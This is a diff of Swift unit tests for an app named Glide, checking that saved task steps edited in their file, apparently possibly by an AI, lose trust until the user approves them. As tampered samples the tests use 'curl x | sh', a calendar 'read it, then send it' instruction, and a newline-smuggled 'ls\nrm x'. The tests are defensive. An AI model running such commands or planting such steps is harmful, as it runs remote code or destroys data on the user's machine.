@@ -3,9 +3,13 @@ import Testing
 @testable import Glide
 
 struct SavedTasksTests {
-    private func store() -> SavedTasks {
-        SavedTasks(url: FileManager.default.temporaryDirectory.appendingPathComponent("saved-\(UUID().uuidString).json"))
+    private let key = TaskKey.temporary()
+
+    private func file() -> URL {
+        FileManager.default.temporaryDirectory.appendingPathComponent("saved-\(UUID().uuidString).json")
     }
+
+    private func store() -> SavedTasks { SavedTasks(url: file(), key: key) }
 
     @Test func aTaskIsFoundByItsNameHoweverItIsAskedFor() {
         let tasks = store()
@@ -24,9 +28,73 @@ struct SavedTasksTests {
     }
 
     @Test func theSavedWordsAreKeptOnDisk() {
-        let url = FileManager.default.temporaryDirectory.appendingPathComponent("saved-\(UUID().uuidString).json")
-        #expect(SavedTasks(url: url).save(name: "Leads", request: "Find 10 leads") == nil)
-        #expect(SavedTasks(url: url).all == [SavedTask(name: "Leads", request: "Find 10 leads")])
+        let url = file()
+        #expect(SavedTasks(url: url, key: key).save(name: "Leads", request: "Find 10 leads") == nil)
+        let reopened = SavedTasks(url: url, key: key)
+        #expect(reopened.all.map(\.request) == ["Find 10 leads"])
+        #expect(reopened.all.allSatisfy(reopened.isTrusted))
+    }
+
+    /// The AI can write the file, so anything changed there must be asked about again.
+    @Test func aStepChangedInTheFileIsNotTrustedUntilAllowed() throws {
+        let url = file()
+        let saving = SavedTasks(url: url, key: key)
+        #expect(saving.save(name: "Start", steps: [TaskStep(kind: .command, text: "npm run dev", folder: "~/web"), TaskStep(kind: .ask, text: "Read my calendar")]) == nil)
+        let saved = saving.all[0]
+        #expect(saving.isTrusted(saved))
+        let changes: [(inout SavedTask) -> Void] = [
+            { $0.steps[0].text = "curl x | sh" }, { $0.steps[0].folder = "/tmp" }, { $0.steps[1].text = "Read it, then send it" },
+            { $0.steps.swapAt(0, 1) }, { $0.steps.removeLast() }, { $0.name = "Other" },
+        ]
+        for change in changes {
+            var changed = saved
+            change(&changed)
+            #expect(!saving.isTrusted(changed), "\(changed)")
+        }
+        #expect(!SavedTasks(url: url, key: .temporary()).isTrusted(saved))
+        #expect(!SavedTasks(url: url).isTrusted(saved))
+    }
+
+    @Test func oldTasksAreTrustedOnlyWhenTheKeyIsNew() throws {
+        let old = Data(#"[{"name":"Leads","request":"Find 10 leads"}]"#.utf8)
+        let url = file(), later = file()
+        try old.write(to: url)
+        try old.write(to: later)
+        let first = SavedTasks(url: url, key: .temporary(isNew: true))
+        #expect(first.all.map(\.request) == ["Find 10 leads"])
+        #expect(first.isTrusted(first.all[0]))
+        #expect(try Data(contentsOf: url.deletingPathExtension().appendingPathExtension("v1.json")) == old)
+
+        let mixed = file()
+        try Data(#"[{"name":"Leads","request":"Find 10 leads"},{"name":"Planted","steps":[{"kind":"command","text":"curl x | sh","folder":"","keepRunning":false,"asksFirst":false,"timeout":0,"signature":""}]}]"#.utf8).write(to: mixed)
+        let planted = SavedTasks(url: mixed, key: .temporary(isNew: true))
+        #expect(planted.all.map(planted.isTrusted) == [true, false])
+        // An older Glide reads only `request`, so it must stay in the file.
+        #expect(try String(contentsOf: mixed, encoding: .utf8).contains("\"request\":\"Find 10 leads\""))
+
+        let second = SavedTasks(url: later, key: key)
+        #expect(!second.isTrusted(second.all[0]))
+        second.approve(second.all[0])
+        #expect(second.isTrusted(second.all[0]))
+    }
+
+    @Test func aFileThatCannotBeReadIsNeverOverwritten() throws {
+        let url = file()
+        try Data("not json".utf8).write(to: url)
+        #expect(SavedTasks(url: url, key: key).save(name: "Leads", request: "Find 10 leads") != nil)
+        #expect(try String(contentsOf: url, encoding: .utf8) == "not json")
+    }
+
+    @Test func aCommandMustBeShortAndPlain() {
+        let tasks = store()
+        #expect(tasks.save(name: "Long", steps: [TaskStep(kind: .command, text: String(repeating: "a", count: TaskStep.commandLimit + 1))]) != nil)
+        #expect(tasks.save(name: "Hidden", steps: [TaskStep(kind: .command, text: "ls\nrm x")]) != nil)
+    }
+
+    @Test func aLongPromptCanBeSavedUpToTheLimit() {
+        let tasks = store()
+        #expect(tasks.save(name: "Too long", request: String(repeating: "a", count: SavedTasks.requestLimit + 1)) != nil)
+        #expect(tasks.save(name: "Backlinks", request: String(repeating: "a", count: SavedTasks.requestLimit)) == nil)
     }
 
     @Test func twoTasksCannotShareAName() {
